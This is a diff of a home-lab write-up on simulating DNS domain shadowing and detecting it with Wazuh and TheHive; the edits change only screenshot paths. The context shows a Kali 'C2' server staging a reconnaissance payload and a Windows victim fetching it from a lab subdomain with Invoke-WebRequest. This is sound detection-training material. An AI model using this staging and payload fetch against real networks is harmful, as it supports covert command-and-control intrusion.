@@ -33,7 +33,7 @@ ns1       IN  A   192.168.239.130
 win10     IN  A   192.168.239.120
 kali      IN  A   192.168.239.129
 v9a7j4c59 IN  A   192.168.239.129
-![BIND9 Zone Configuration](01-bind9-zone.png)
+![BIND9 Zone Configuration](Dns-Shadowing/Screenshot%20from%202026-12-04%2018-42-57.png)
 
 ### 2. C2 Staging & Victim DNS Resolution / Payload Fetch
 On the Kali Linux host (192.168.239.129), a staging directory was created hosting index.html and payload.txt (whoami && ipconfig /all), served via a Python HTTP listener on port 80:
@@ -42,7 +42,7 @@ mkdir -p ~/domain-shadowing && cd ~/domain-shadowing
 echo "<h1>Trusted Portal - Malicious C2 Server</h1>" > index.html
 echo "whoami && ipconfig /all" > payload.txt
 sudo python3 -m http.server 80
-![Kali C2 Server](02-kali-c2-server.png)
+![Kali C2 Server](Dns-Shadowing/02-kali-c2-server.png)
 
 On the Windows 10 victim endpoint (DESKTOP-I9QMDH9), PowerShell was used to flush the local DNS resolver cache, verify DNS resolution of v9a7j4c59.lab.local to 192.168.239.129 via nslookup, and fetch payload.txt (HTTP 200 OK) via Invoke-WebRequest:
 
@@ -51,7 +51,7 @@ nslookup v9a7j4c59.lab.local
 Invoke-WebRequest -Uri "[http://v9a7j4c59.lab.local/payload.txt](http://v9a7j4c59.lab.local/payload.txt)" -UseBasicParsing
 | DNS Resolution & Request Initiation | HTTP 200 OK Payload Response |
 | :---: | :---: |
-| ![Windows 10 DNS Lookup](03-win10-dns-lookup.png) | ![Windows 10 HTTP Response](04-win10-web-response.png) |
+| ![Windows 10 DNS Lookup](Dns-Shadowing/03-win10-dns-lookup.png) | ![Windows 10 HTTP Response](Dns-Shadowing/04-win10-web-response.png) |
 
 ---
 
@@ -72,9 +72,9 @@ A custom high-severity detection rule (ID: 100510, Level: 12) was authored in /v
 ### 3. SIEM Alert Verification
 Immediately upon querying v9a7j4c59.lab.local from DESKTOP-I9QMDH9, Wazuh triggered a Level 12 alert capturing the initiating binary (powershell.exe), queried domain (v9a7j4c59.lab.local), resolved C2 IP (192.168.239.129), and MITRE ATT&CK mapping (T1584.001).
 
-![Wazuh Alert Dashboard](05-wazuh-alert-events.png)
+![Wazuh Alert Dashboard](Dns-Shadowing/Screenshot%20from%202026-12-04%2022-03-26.png)
 
-![Wazuh Document Details](06-wazuh-document-details.png)
+![Wazuh Document Details](Dns-Shadowing/Screenshot%20from%202026-12-04%2022-04-14.png)
 
 ---
 
@@ -85,25 +85,25 @@ The Wazuh alert was forwarded to TheHive and escalated into Case #87 (Domain Sha
 
 | Incoming Alert Queue in TheHive | Case #87 Investigation Overview |
 | :---: | :---: |
-| ![TheHive Alerts](07-thehive-alert-queue.png) | ![TheHive Case Overview](08-thehive-case-overview.png) |
+| ![TheHive Alerts](Dns-Shadowing/Screenshot%20from%202026-12-04%2022-09-22.png) | ![TheHive Case Overview](Dns-Shadowing/Screenshot%20from%202026-12-04%2022-18-17.png) |
 
 ### 2. MITRE ATT&CK TTP Mapping
 The incident was mapped in TheHive's TTPs tab to **Resource Development -> Compromise Infrastructure: Domains (T1584.001)** to document the adversary's DNS staging technique.
 
 | TTP Mapping (T1584.001) | MITRE ATT&CK Technique Preview |
 | :---: | :---: |
-| ![TheHive TTPs](09-thehive-ttps.png) | ![TheHive TTP Preview](10-thehive-ttp-preview.png) |
+| ![TheHive TTPs](Dns-Shadowing/Screenshot%20from%202026-12-04%2022-38-39.png) | ![TheHive TTP Preview](Dns-Shadowing/Screenshot%20from%202026-12-04%2022-38-50.png) |
 
 ### 3. Observable Extraction & Cortex Enrichment
 Two Indicators of Compromise (Observables) were added, flagged as **IOC and Sighted, and enriched via Cortex** (VirusTotal_GetReport_3_1):
 - Domain: v9a7j4c59.lab.local (Tags: domain-shadowing, malicious-subdomain, dns)
 - IP Address: 192.168.239.129 (Tags: c2-server, attacker-ip)
 
-![TheHive Observables List](11-thehive-observables.png)
+![TheHive Observables List](Dns-Shadowing/Screenshot%20from%202026-12-04%2022-39-12.png)
 
 | IP Observable Enrichment (192.168.239.129) | Domain Observable Enrichment (v9a7j4c59.lab.local) |
 | :---: | :---: |
-| ![IP Observable](12-thehive-observable-ip.png) | ![Domain Observable](13-thehive-observable-domain.png) |
+| ![IP Observable](Dns-Shadowing/Screenshot%20from%202026-12-04%2022-39-20.png) | ![Domain Observable](Dns-Shadowing/Screenshot%20from%202026-12-04%2022-39-28.png) |
 
 ### 4. Case Closure & Verdict
 - Classification: True Positive
